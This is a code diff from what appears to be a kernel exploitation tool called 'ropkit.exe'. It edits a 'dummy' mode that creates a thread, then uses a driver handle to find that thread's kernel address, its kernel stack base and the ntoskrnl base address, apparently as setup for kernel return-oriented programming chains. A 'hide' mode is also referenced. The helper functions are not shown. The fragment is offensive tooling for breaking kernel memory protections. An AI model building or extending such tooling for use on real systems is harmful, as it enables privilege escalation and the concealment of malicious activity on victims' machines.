@@ -17,8 +17,7 @@ int main(int argc, char** argv) {
 
 
 
-    UINT64 base = getntoskrnlbase(driver);
-    printf("nroskrnlbase: %llx\n", base);
+
 
     if (argc < 2) {
         printf("Call like so: ropkit.exe mode value. Curent modes:\n");
@@ -39,13 +38,25 @@ int main(int argc, char** argv) {
     string mode = argv[1];
     if (mode == "dummy") {
         HANDLE getthreadHandle = createdummyThread();
-
+        DWORD tid = GetThreadId(getthreadHandle);
         if (getthreadHandle == (HANDLE)-1)
         {
             printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError());
             return 1;
         }
         printf("[+] Created the \"dummy thread\"!\n");
+
+
+        UINT64 tidaddr = tidfinder(driver, tid);
+        printf("tid found: %llx\n", tidaddr);
+
+        UINT64 stackbase = stackbasefinder(driver, tidaddr);
+        printf("stack base of thread: %llx\n", stackbase);
+        
+        UINT64 base = getntoskrnlbase(driver);
+        printf("nroskrnlbase: %llx\n", base);
+
+   
     }
 
     else if (mode == "hide" && argc == 3) {
